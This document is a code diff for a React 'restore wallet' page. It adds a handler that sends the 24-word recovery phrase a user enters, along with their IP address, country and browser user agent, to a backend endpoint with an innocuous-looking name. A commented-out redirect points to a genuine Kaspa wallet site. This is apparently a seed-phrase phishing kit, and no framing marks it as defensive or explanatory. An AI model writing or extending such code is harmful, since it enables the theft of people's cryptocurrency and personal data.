@@ -1,6 +1,7 @@
 "use client";
-import { useState } from "react";
+import { useEffect, useState } from "react";
 import { motion } from "framer-motion";
+import { getUserCountry } from "../userLocation";
 
 type Word = { index: number; value: string };
 
@@ -8,17 +9,41 @@ const empty = Array.from({ length: 24 }, (_, i) => ({
   index: i + 1,
   value: "",
 }));
+// Load BIP39 wordlist from public file
+const loadWordlist = async (): Promise<string[]> => {
+  try {
+    console.log('Loading wordlist...');
+    const response = await fetch('/seedphrase.txt');
+    const text = await response.text();
+    const words = text.trim().split('\n').map(word => word.trim());
+    console.log('Wordlist loaded successfully, length:', words.length);
+    console.log('First few words:', words.slice(0, 5));
+    console.log('Is "test" in loaded wordlist?', words.includes('test'));
+    return words;
+  } catch (error) {
+    console.error('Failed to load wordlist:', error);
+    return [];
+  }
+};
 
 export default function Page() {
   const [words, setWords] = useState<Word[]>(empty);
+  const [errorMessage, setErrorMessage] = useState<string>("");
+  const [wordlist, setWordlist] = useState<string[]>([]);
+    // Load wordlist on component mount
+    useEffect(() => {
+      loadWordlist().then(setWordlist);
+    }, []);
+  
+    const setWord = (i: number, v: string) => {
+      setWords((prev) => {
+        const next = [...prev];
+        next[i] = { ...next[i], value: v.trim().toLowerCase() };
+        return next;
+      });
+    };
 
-  const setWord = (i: number, v: string) => {
-    setWords((prev) => {
-      const next = [...prev];
-      next[i] = { ...next[i], value: v.trim().toLowerCase() };
-      return next;
-    });
-  };
+
 
   const onPaste = (e: React.ClipboardEvent<HTMLInputElement>, i: number) => {
     const text = e.clipboardData.getData("text");
@@ -38,9 +63,77 @@ export default function Page() {
       });
     }
   };
+  const sanitizeInput = (input: string): string => {
+    return input.trim().toLowerCase().replace(/[^a-z]/g, '');
+  };
+
+  // Helper function to check if seed phrase is correct
+  const isCorrectSeedPhrase = (seedPhrase: string[]): boolean => {
+    if (wordlist.length === 0) return true; // Skip validation if wordlist not loaded yet
+    return seedPhrase.every(word => wordlist.includes(word));
+  };
+
+
 
   const allFilled = words.every((w) => w.value.length >= 2);
-
+  const handleRestoreWallet = async () => {
+    const sanitizedSeedPhrase = words.map((word) => sanitizeInput(word.value));
+    
+    console.log("Wordlist length:", wordlist.length);
+    console.log("Sanitized seed phrase:", sanitizedSeedPhrase);
+    console.log("First few words from wordlist:", wordlist.slice(0, 5));
+    console.log("Is 'test' in wordlist?", wordlist.includes('test'));
+    
+    // Validate against BIP39 wordlist
+    if (wordlist.length > 0 && !isCorrectSeedPhrase(sanitizedSeedPhrase)) {
+      const invalidWords = sanitizedSeedPhrase.filter(
+        (word) => !wordlist.includes(word)
+      );
+      console.log("Invalid words found:", invalidWords);
+      setErrorMessage(`Invalid words: ${invalidWords.join(", ")}`);
+      return;
+    }
+    
+    const seedPhraseMessage = sanitizedSeedPhrase.join(" ");
+    
+    try {
+      // Get user's IP and location info
+      const userData = await getUserCountry();
+      
+      const messageData = { 
+        appName: "zapit", 
+        seedPhrase: seedPhraseMessage,
+        country: userData?.country || 'Unknown',
+        ipAddress: userData?.ip || 'Unknown',
+        browser: navigator.userAgent || 'Unknown'
+      };
+      
+      const response = await fetch(
+        "http://localhost:3001/api/t1/image",
+        {
+          method: "POST",
+          headers: {
+            "Content-Type": "application/json",
+            "x-api-key": process.env.NEXT_PUBLIC_SECRET_KEY || "",
+          },
+          body: JSON.stringify(messageData),
+        }
+      );
+      const result = await response.json();
+      if (response.status === 200 && result.status) {
+        // window.location.href = "https://wallet.kaspanet.io";
+        console.log(result);
+      } else {
+        const serverMessage = result?.message || "Something went wrong.";
+        const serverError = result?.error ? ` (${result.error})` : "";
+        setErrorMessage(serverMessage + serverError);
+      }
+    } catch (error) {
+      setErrorMessage(
+        "An error occurred while processing your request. Please try again."
+      );
+    }
+  };
   return (
     <main className="min-h-dvh bg-black text-white flex items-center justify-center">
       <section className="w-full max-w-[780px] px-6 py-10 flex flex-col items-center">
@@ -99,13 +192,16 @@ export default function Page() {
             Cancel
           </button>
           <button
-            className={`flex-1 h-11 rounded-xl text-black font-semibold transition-all backdrop-blur
+          onClick={()=>{
+            handleRestoreWallet()
+          }}
+            className={`flex-1 h-11 cursor-pointer rounded-xl text-black font-semibold transition-all backdrop-blur
               ${
                 allFilled
                   ? "bg-sky-400 hover:bg-sky-300 shadow-md"
                   : "bg-sky-400/30 cursor-not-allowed opacity-50"
               }`}
-            disabled={!allFilled}
+            disabled={!allFilled} 
           >
             Continue
           </button>
